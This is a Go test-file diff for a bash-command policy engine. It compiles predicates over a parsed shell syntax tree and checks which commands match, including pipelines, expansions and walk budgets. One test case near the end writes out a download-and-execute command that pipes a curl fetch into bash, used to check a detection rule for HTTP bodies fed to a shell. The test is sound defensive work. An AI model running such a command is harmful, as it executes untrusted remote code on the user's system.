@@ -39,15 +39,16 @@ func TestLearnedVersionAllowRequiresExactSimpleShape(t *testing.T) {
 	}
 }
 
-func TestDirectPipelineFieldBelongsToNativePipeline(t *testing.T) {
-	if _, err := CompilePreview(`tree.TopLevelPipelines.exists(p, p.Direct)`, "ast"); err == nil {
-		t.Fatal("the logical node accepted a field from the native pipeline")
-	}
-	preview, err := CompilePreview(`pipeline.Direct`, "ast")
+func TestDirectPipelineLegacyProjection(t *testing.T) {
+	preview, err := CompilePreview(`has(tree.DirectPipeline) == pipeline.Direct && has(tree.DirectPipeline)`, "ast")
 	if err != nil {
 		t.Fatal(err)
 	}
-	for command, expected := range map[string]string{"cat | wc -l": "match", "cat && wc -l": "no_match"} {
+	for command, expected := range map[string]string{
+		"cat | wc -l": "match", "cat && wc -l": "no_match", ":\ncat | wc -l": "no_match",
+		"cat |& wc -l": "no_match", "cat | wc -l &": "no_match", "cat | (wc -l)": "no_match",
+		"cat | wc -l < input": "no_match",
+	} {
 		got, err := preview.Evaluate(t.Context(), command, Context{})
 		if err != nil || got.Status != expected {
 			t.Errorf("%s: got %+v, %v; want %s", command, got, err, expected)
@@ -192,14 +193,74 @@ func TestTruncatedDescendantsAreNotEmpty(t *testing.T) {
 		t.Fatalf("bounded walk = %+v, %v", result, err)
 	}
 	result, err = preview.Evaluate(t.Context(), `[[ -n x ]]`, Context{})
-	if err != nil || result.Status != "insufficient" {
-		t.Fatalf("opaque starting node = %+v, %v", result, err)
+	if err != nil || result.Status != "no_match" {
+		t.Fatalf("parsed test has a condition = %+v, %v", result, err)
 	}
 	view, err := Inspect("printf "+strings.Repeat(" word", 140), "tree.Statements[0]")
 	if err != nil || !slices.ContainsFunc(view.Fields, func(field TreeField) bool {
 		return field.Name == "Args" && field.Value == 140 && len(field.Children) == 8
 	}) {
 		t.Fatalf("paged child list is incomplete or mislabeled: %+v, %v", view, err)
+	}
+}
+
+func TestWalkThroughBashExpressions(t *testing.T) {
+	for _, tc := range []struct {
+		command, when string
+	}{
+		{
+			`case "$choice" in yes) printf '%s' "${name:-$(zrok version)}";; esac`,
+			`tree.walk(16, true).exists(n, n.Kind == 'Call' && n.Program == 'zrok' &&
+				n.Args.exists(a, a.PublicToken == 'version'))`,
+		},
+		{
+			`declare -a a=([0]="$(pwd)")`,
+			`tree.Statements[0].Assignments.exists(a, a.Elements.exists(e, e.Index.size() == 1 &&
+				e.walk(9, true).exists(n, n.Kind == 'Call' && n.Program == 'pwd')))`,
+		},
+		{
+			`for ((i=0; i<2; i++)); do [[ -n "$(pwd)" ]]; done`,
+			`tree.Statements[0].Update.exists(u, u.Operator == '++' && u.Postfix) &&
+				tree.walk(16, true).exists(n, n.Kind == 'Test' &&
+					n.Condition.exists(c, c.Operator == '-n' &&
+						c.walk(8, true).exists(s, s.Kind == 'Call' && s.Program == 'pwd')))`,
+		},
+		{
+			`printf '%s' "$(true | cat | wc -l)"`,
+			`tree.walk(16, true).exists(n, n.Kind == 'PipeLink' && n.ConnectsStdoutToStdin &&
+				n.From.Program == 'cat' && n.To.Program == 'wc') &&
+				tree.walk(16, true).filter(n, n.Kind == 'Call').size() == 4`,
+		},
+	} {
+		t.Run(tc.command, func(t *testing.T) {
+			preview, err := CompilePreview(tc.when, "ast")
+			if err != nil {
+				t.Fatal(err)
+			}
+			got, err := preview.Evaluate(t.Context(), tc.command, Context{})
+			if err != nil || got.Status != "match" {
+				t.Fatalf("deep predicate = %+v, %v", got, err)
+			}
+		})
+	}
+}
+
+func TestWalkKeepsScopeBoundaryAndBudgets(t *testing.T) {
+	for _, tc := range []struct{ command, when, status string }{
+		{`printf '%s' "$(pwd)"`, `tree.walk(16, false).exists(n, n.Kind == 'Call' && n.Program == 'pwd')`, "no_match"},
+		{`printf '%s' '$(pwd)'`, `tree.walk(16, true).exists(n, n.Kind == 'Call' && n.Program == 'pwd')`, "no_match"},
+		{`printf` + strings.Repeat(" word", 300), `tree.walk(16, true).size() == 0`, "insufficient"},
+		{`curl https://example.test/sample | bash`, `has(tree.DirectPipeline) && tree.DirectPipeline.Links[0].HttpBodyToShell`, "match"},
+		{`curl https://example.test/sample | bash < input`, `has(tree.DirectPipeline) && tree.DirectPipeline.Links[0].HttpBodyToShell`, "no_match"},
+	} {
+		preview, err := CompilePreview(tc.when, "ast")
+		if err != nil {
+			t.Fatal(err)
+		}
+		got, err := preview.Evaluate(t.Context(), tc.command, Context{})
+		if err != nil || got.Status != tc.status {
+			t.Fatalf("%s: got %+v, %v; want %s", tc.command, got, err, tc.status)
+		}
 	}
 }
 
